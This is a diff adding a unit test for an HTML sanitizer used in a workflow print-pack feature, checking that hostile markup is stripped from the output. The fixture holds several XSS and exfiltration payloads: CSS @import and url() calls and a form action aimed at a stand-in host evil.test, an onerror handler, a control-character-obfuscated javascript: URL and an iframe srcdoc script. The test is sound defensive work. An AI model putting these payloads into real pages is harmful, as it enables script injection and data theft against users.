@@ -55,4 +55,25 @@ describe("workflow print pack transport boundaries", () => {
     expect(html).toContain("invoice-one"); expect(html).toContain("invoice-two");
     expect(html).not.toContain("window.print()"); expect(html).not.toContain("/run.js"); expect(html).toContain("/vendor/doc-toolbar.js"); expect(html).toContain("A&lt;"); expect(html).toContain("doc-btn-print");
   });
+
+  it("strips <template>, body <style>, CSS @import/url exfiltration, and C0-obfuscated javascript: URLs (EDGE-07)", () => {
+    const hostile =
+      "<html><head><style>@import url('https://evil.test/x.css'); .ok{color:#000} .leak{background:url(https://evil.test/p)}</style></head>" +
+      "<body><template><img src=x onerror=alert(1)><script>evil()</script></template>" +
+      "<style>body{background:red}</style>" +
+      "<a href='\u0001javascript:alert(1)'>bad</a>" +
+      "<iframe srcdoc='<script>1</script>'></iframe>" +
+      "<form action='https://evil.test/steal'><button>ok</button></form>" +
+      "<p>safe-text</p></body></html>";
+    const out = workflowPrintPackHtml([{ title: "pack", html: hostile }]);
+    expect(out).toContain("safe-text");
+    expect(out).not.toContain("<template");
+    expect(out).not.toContain("onerror=");
+    expect(out).not.toContain("evil()");
+    expect(out).not.toContain("@import");
+    expect(out).not.toContain("https://evil.test");
+    expect(out).not.toContain("javascript:");
+    expect(out).not.toContain("srcdoc");
+    expect(out).not.toContain("<form");
+  });
 });
